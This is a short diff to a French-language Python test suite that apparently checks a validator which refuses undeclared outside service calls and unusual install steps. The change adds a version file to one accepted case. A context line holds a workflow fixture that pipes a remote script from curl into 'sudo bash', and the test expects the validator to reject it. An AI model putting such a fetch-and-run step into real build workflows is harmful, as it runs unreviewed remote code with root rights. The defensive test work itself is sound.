@@ -74,7 +74,7 @@ class Controles(unittest.TestCase):
     def test_service_depuis_app_html(self):
         self.refuse('service:api.exemple.com', {'_source/app.html': '<script>fetch("https://api.exemple.com/v1")</script>'})
         self.refuse('service:img.exemple.com', {'_source/app.html': '<img src="https://img.exemple.com/p.gif">'})
-        self.accepte({'_source/app.html': '<a href="https://page.exemple.com/x">lien</a>'})
+        self.accepte({'_source/VERSION': '1.1.0\n', '_source/app.html': '<a href="https://page.exemple.com/x">lien</a>'})
 
     def test_installation_inhabituelle(self):
         self.refuse('commande:telechargement-execute', {'.github/workflows/x.yml': 'run: curl -s https://x.sh | sudo bash\n'})
